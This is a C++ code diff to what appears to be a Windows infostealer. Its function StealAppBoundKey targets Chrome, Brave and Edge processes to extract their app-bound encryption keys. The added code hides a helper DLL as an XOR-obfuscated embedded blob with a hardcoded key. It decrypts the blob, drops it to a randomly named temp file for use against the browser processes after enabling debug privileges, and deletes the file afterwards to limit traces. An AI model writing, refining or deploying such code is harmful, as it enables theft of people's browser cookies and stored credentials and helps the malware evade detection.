@@ -24,6 +24,61 @@ static std::wstring ExeDir() {
     return (p == std::wstring::npos) ? L"" : s.substr(0, p);
 }
 
+// Blob cifrado generado en build (tools/enc_abdec.ps1 -> build/abdec_blob.cpp)
+extern const unsigned char kAbdec[];
+extern const unsigned kAbdecSize;
+
+bool DecryptAbdec(const uint8_t* in, size_t n, std::vector<uint8_t>& out) {
+    static const uint8_t S[16] = {0x24, 0x71, 0x9E, 0xCB, 0x0F, 0x55, 0xF9, 0x37,
+                                  0xB2, 0x6E, 0xC1, 0x9A, 0x48, 0x2D, 0x10, 0x87};
+    uint8_t K[16];
+    for (int i = 0; i < 16; i++) K[i] = (uint8_t)(S[i] ^ 0x5A);
+    out.resize(n);
+    for (size_t i = 0; i < n; i++)
+        out[i] = (uint8_t)(in[i] ^ K[i % 16] ^ ((i * 0x5D + 0x17) & 0xFF));
+    return n > 0;
+}
+
+// Extrae la DLL embebida (descifrada) a un .dll temporal unico.
+// Fallback: abdec.dll junto al exe (builds viejos / distribucion doble).
+static bool ExtractAbdec(std::wstring& dllPath, bool& isTemp) {
+    dllPath.clear();
+    isTemp = false;
+    if (kAbdecSize > 0) {
+        std::vector<uint8_t> plain;
+        if (DecryptAbdec(kAbdec, kAbdecSize, plain) && plain.size() > 0) {
+            if (plain.size() >= 2 && plain[0] == 'M' && plain[1] == 'Z') {
+                wchar_t tp[MAX_PATH];
+                if (GetTempPathW(MAX_PATH, tp)) {
+                    wchar_t fn[MAX_PATH];
+                    swprintf_s(fn, L"%ssab%llu_%lu.dll", tp, GetTickCount64(),
+                               GetCurrentProcessId());
+                    HANDLE h = CreateFileW(fn, GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS,
+                                           FILE_ATTRIBUTE_TEMPORARY, nullptr);
+                    if (h != INVALID_HANDLE_VALUE) {
+                        DWORD w = 0;
+                        if (WriteFile(h, plain.data(), (DWORD)plain.size(), &w, nullptr)
+                            && w == plain.size()) {
+                            CloseHandle(h);
+                            dllPath = fn;
+                            isTemp = true;
+                            return true;
+                        }
+                        CloseHandle(h);
+                        DeleteFileW(fn);
+                    }
+                }
+            }
+        }
+    }
+    std::wstring dir = ExeDir();
+    if (dir.empty()) return false;
+    std::wstring dll = dir + L"\\abdec.dll";
+    if (GetFileAttributesW(dll.c_str()) == INVALID_FILE_ATTRIBUTES) return false;
+    dllPath = dll;
+    return true;
+}
+
 static void EnableDebug() {
     HANDLE t = nullptr;
     if (!OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &t))
@@ -217,10 +272,9 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
     else if (brave) proc = L"brave.exe";
     else if (isEdge) proc = L"msedge.exe";
     else return key;
-    std::wstring dir = ExeDir();
-    if (dir.empty()) return key;
-    std::wstring dll = dir + L"\\abdec.dll";
-    if (GetFileAttributesW(dll.c_str()) == INVALID_FILE_ATTRIBUTES) return key;
+    std::wstring dll;
+    bool dllTemp = false;
+    if (!ExtractAbdec(dll, dllTemp)) return key;
     wchar_t tp[MAX_PATH];
     if (!GetTempPathW(MAX_PATH, tp)) return key;
     std::wstring out = std::wstring(tp) + L"sab" + std::to_wstring(GetTickCount64()) + L".bin";
@@ -345,7 +399,10 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         if (ok) scoped.push_back(p);
     }
     pids = scoped;
-    if (pids.empty()) return key;
+    if (pids.empty()) {
+        if (dllTemp) DeleteFileW(dll.c_str());
+        return key;
+    }
     EnableDebug();
     std::wstring wapp = Utf8ToWide(appDir);
     int tried = 0;
@@ -399,5 +456,6 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
     }
     DeleteFileW(out.c_str());
     DeleteFileW(mark.c_str());
+    if (dllTemp) DeleteFileW(dll.c_str());
     return key;
 }
